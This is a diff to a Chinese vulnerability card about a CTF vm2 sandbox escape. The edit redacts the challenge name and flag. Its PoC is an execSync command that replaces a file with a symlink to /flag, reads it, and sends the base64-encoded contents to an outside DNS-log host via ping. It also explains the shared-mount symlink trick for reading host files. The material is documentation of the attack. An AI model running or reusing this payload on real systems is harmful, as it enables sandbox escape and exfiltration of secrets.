@@ -29,7 +29,7 @@ updated: '2026-11-12'
 verification:
   verified_by: verifier-V558
   verified_at: '2026-11-12T00:50:21+08:00'
-  notes: 已对照原文与图：图06 payload 为 execSync 调用 ping，命令替换内依次 rm /app/error.txt、ln -s /flag /app/error.txt、cat /app/error.txt，再经 base64 拼入 uth1r9.dnslog.cn，平台错误面板回显 L3HCTF{E5C4pEd_h0w_c0uld_Y0U_Re4D_me}，与卡一致；原文未展开“宿主侧读取”分工，卡已标 confidence medium 并注明由现象与 Tunnel Manager（docker run -v <flags_dataDir>:/data）源码推断，属合理推断。dedup top 候选为 crontab 改写、procfs/core_pattern、docker.sock 等挂载逃逸，sink 与利用步骤不同，new 成立。未验证点：未复跑；宿主侧读取机制为推断。
+  notes: 已对照原文与图：图06 payload 为 execSync 调用 ping，命令替换内依次 rm /app/error.txt、ln -s /flag /app/error.txt、cat /app/error.txt，再经 base64 拼入 uth1r9.dnslog.cn，平台错误面板回显 flag{...}，与卡一致；原文未展开“宿主侧读取”分工，卡已标 confidence medium 并注明由现象与 Tunnel Manager（docker run -v <flags_dataDir>:/data）源码推断，属合理推断。dedup top 候选为 crontab 改写、procfs/core_pattern、docker.sock 等挂载逃逸，sink 与利用步骤不同，new 成立。未验证点：未复跑；宿主侧读取机制为推断。
 ---
 
 ## 一句话结论
@@ -63,13 +63,13 @@ verification:
 
 ## PoC
 
-原文在 L3HCTF escape-web 题中，vm2 逃逸取得 `execSync` 后执行：
+原文在某 CTF 题中，vm2 逃逸取得 `execSync` 后执行：
 
 ```javascript
 execSync('ping $(echo $(rm /app/error.txt && ln -s /flag /app/error.txt && cat /app/error.txt)|base64 -w0)uth1r9.dnslog.cn')
 ```
 
-错误面板直接回显 `L3HCTF{E5C4pEd_h0w_c0uld_Y0U_Re4D_me}`，说明共享挂载目录中的软链接使读取者拿到了容器外文件。参考的 Tunnel Manager 源码显示容器以 `docker run -v <flags_dataDir>:/data` 挂载可控目录，属同类配置缺陷。
+错误面板直接回显 `flag{...}`，说明共享挂载目录中的软链接使读取者拿到了容器外文件。参考的 Tunnel Manager 源码显示容器以 `docker run -v <flags_dataDir>:/data` 挂载可控目录，属同类配置缺陷。
 
 ## 变体与关联
 
